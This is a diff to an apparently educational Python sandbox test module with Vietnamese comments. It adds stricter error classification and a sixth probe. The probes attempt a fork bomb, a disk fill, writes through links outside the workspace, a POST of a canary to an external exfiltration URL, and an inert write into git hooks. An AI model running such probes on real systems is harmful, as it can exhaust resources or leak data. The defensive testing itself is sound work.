@@ -1,9 +1,11 @@
-"""Năm probe tấn công chính sandbox của bạn (phần 4). Chạy BÊN TRONG sandbox.
+"""Sáu probe tấn công chính sandbox của bạn (phần 4). Chạy BÊN TRONG sandbox.
 
-Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). Mọi kết quả khác coi như lọt.
+Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). Mọi kết quả khác coi như chưa chứng minh được phòng thủ, được ASR tính như lọt.
 Probe được thiết kế có giới hạn: không làm treo máy nếu lỡ chạy ngoài sandbox.
 """
 import errno
+import sys
+import urllib.error
 import os
 import subprocess
 import urllib.request
@@ -21,8 +23,8 @@ def fork_probe(n: int = 500) -> str:
         for _ in range(n):
             procs.append(subprocess.Popen(["sleep", "5"]))
         return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
-        return "blocked"
+    except OSError as e:
+        return classify_error("fork_bomb", e, {errno.EAGAIN})
     finally:
         for p in procs:
             p.kill()
@@ -65,9 +67,7 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
                 f.flush()
         return "LEAKED"
     except OSError as e:
-        if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
-            return "blocked"
-        return f"error: {e}"
+        return classify_error("disk_fill", e, {errno.ENOSPC, errno.EDQUOT, errno.EFBIG})
     finally:
         if not existed and os.path.isfile(path):
             os.remove(path)
@@ -79,8 +79,8 @@ def _write_through(make_link, link: str) -> str:
         with open(link, "a") as f:
             f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except OSError as e:
+        return classify_error("link", e, {errno.EACCES, errno.EPERM, errno.EROFS})
     finally:
         if os.path.lexists(link):
             os.remove(link)
@@ -101,5 +101,34 @@ def exfil_probe(canary: str) -> str:
     try:
         urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except urllib.error.HTTPError as e:
+        print(f"exfiltration: HTTP {e.code}: {e.reason}", file=sys.stderr)
+        return "blocked" if e.code == 403 else f"error: HTTP {e.code}"
+    except OSError as e:
+        reason = getattr(e, "reason", e)
+        error = reason if isinstance(reason, OSError) else e
+        return classify_error("exfiltration", error, {errno.ENETUNREACH, errno.EACCES, errno.EPERM})
+
+
+def classify_error(probe: str, error: OSError, expected: set[int]) -> str:
+    """Giữ bằng chứng lỗi thật; lỗi không liên quan không được tính blocked."""
+    print(f"{probe}: {type(error).__name__}: errno={error.errno}: {error}", file=sys.stderr)
+    return "blocked" if error.errno in expected else f"error: {error}"
+
+
+def git_hook_probe() -> str:
+    """Ghi tối đa 26 byte vào file mồi duy nhất; không tạo hook có thể thực thi."""
+    import tempfile
+    hook_dir = os.environ.get("D24_HOOK_DIR", os.path.abspath(".git/hooks"))
+    target = None
+    try:
+        with tempfile.NamedTemporaryFile(prefix="d24-inert-", dir=hook_dir, delete=False) as f:
+            target = f.name
+            f.write(b"lab inert persistence test")
+        return "LEAKED"
+    except OSError as e:
+        result = classify_error("git_hook", e, {errno.EACCES, errno.EPERM, errno.EROFS})
+        return "blocked" if result == "blocked" else "LEAKED"
+    finally:
+        if target is not None:
+            os.unlink(target)
